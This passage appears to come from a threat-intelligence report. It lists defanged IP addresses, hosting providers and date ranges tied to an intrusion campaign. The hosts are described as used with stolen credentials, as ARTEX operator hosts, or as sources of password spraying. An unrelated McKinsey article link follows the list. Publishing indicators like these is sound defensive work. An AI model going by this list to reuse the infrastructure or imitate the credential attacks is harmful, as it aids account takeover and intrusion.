-123.116.51[.]114
-
-China Unicom
-
-Used with stolen credentials
-
-Oct 31 – Nov 6
-
-5.181.181[.]168
-
-Mynymbox
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-37.77.150[.]119
-
-Proton66
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-45.76.225[.]196
-
-Vultr
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-72.57.131[.]24
-
-—
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-149.255.35[.]138
-
-Hivelocity
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-154.86.0[.]28
-
-LightLayer
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-157.22.126[.]128
-
-Global Transit Systems
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-162.251.248[.]190
-
-—
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-166.0.23[.]89
-
-Evoxt
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-180.178.51[.]150
-
-N963
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-187.77.250[.]192
-
-Hostinger
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-194.59.30[.]231
-
-—
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-199.19.77[.]84
-
-3K33
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-45.199.130[.]250
-
-Zillion Network
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-111.223.247[.]165
-
-BGP Network
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-45.38.20[.]153
-
-Aokigahara
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-85.193.69[.]250
-
-B2 Net Solutions
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-82.29.53[.]185
-
-Hosteons
-
-Used with stolen credentials
-
-Late Oct – Nov 23
-
-68.68.250[.]114
-
-—
-
-ARTEX operator host
-
-Late Oct – Nov 1
-
-192.238.246[.]157
-
-—
-
-ARTEX operator host
-
-Late Oct – Nov 1
-
-104.207.150[.]173
-
-Vultr
-
-ARTEX operator host
-
-Late Oct – Nov 1
-
-2.26.225[.]135
-
-VPSPay Networks
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-109.238.87[.]4
-
-B2 Net Solutions
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-111.223.247[.]202
-
-BGP Network
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-130.94.108[.]151
-
-LIGHT NODE
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-161.77.116[.]139
-
-RingSquared
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-185.87.121[.]140
-
-MDN Technology
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-45.199.130[.]245
-
-Zillion Network
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-2.26.226[.]17
-
-VPSPay Networks
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-2.26.225[.]235
-
-VPSPay Networks
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-134.122.173[.]60
-
-CTG Server
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-130.94.103[.]197
-
-LIGHT NODE
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-76.13.169[.]197
-
-Hostinger
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-82.29.131[.]60
-
-Hosteons
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
-
-Oct 31 – Nov 23
-
-130.94.35[.]151
-
-LIGHT NODE
-
-Stolen credentials + wide probing/spraying (match may be a failed attempt)
 
 ### [Supply chain resilience in a semiconductor-powered world](https://www.mckinsey.com/industries/semiconductors/our-insights/supply-chain-resilience-in-a-semiconductor-powered-world)
 n/d · McKinsey Insights · McKinsey
